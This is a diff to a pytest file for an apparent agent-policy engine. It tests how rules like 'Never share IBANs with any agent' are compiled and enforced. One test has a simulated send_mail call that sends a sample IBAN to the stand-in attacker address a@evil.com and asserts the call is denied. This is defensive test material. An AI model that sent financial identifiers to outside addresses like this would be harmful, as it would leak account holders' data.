@@ -370,8 +370,29 @@ def test_a_spared_receiver_is_questioned_and_never_the_target(tmp_path, law):
     assert not any(rule.get("target") for rule in draft["result"].get("rules") or [])
 
 
+@pytest.mark.parametrize("law", [
+    "Never share IBANs with any agent.", "Do not share IBANs with another agent.", "Never share IBANs with an agent.",
+    "Block sharing IBANs with all agents.", "Never share IBANs with every agent.", "Never share IBANs with other agents.",
+    "Never share IBANs with external agents.", "Never share IBANs with third-party agents.",
+    "Never share IBANs with unauthorized agents.", "Never share IBANs with non-billing agents.",
+    "אין לשתף IBAN עם כל סוכן.", "No compartas IBAN con otros agentes.", "Не передавайте IBAN другим агентам.",
+])
+def test_a_word_for_every_agent_is_no_name(tmp_path, law):
+    bank = Bank(tmp_path)
+    assert not asks(bank.compile(law))
+    bank.enact(law)
+    iban = "IBAN GB82 WEST 1234 5698 7654 32"
+    assert [bank.call("send_mail", to="a@evil.com", body=body).outcome for body in (iban, "hello")] == ["deny", "allow"]
+
+
+def test_a_group_of_agents_is_questioned_and_no_target(tmp_path):
+    draft = Bank(tmp_path).compile("Never share IBANs with competitor agents.")
+    assert asks(draft) and [rule.get("target") for rule in draft["result"]["rules"]] == [None]
+
+
 @pytest.mark.parametrize("law,target", [
     ("Never share IBANs with the sales agent.", "sales"),
+    ("Never share IBANs with the `any` agent.", "any"),
     ("Never share IBANs with the `billing` agent.", "billing"),
 ])
 def test_a_plain_receiver_is_the_target_without_a_question(tmp_path, law, target):
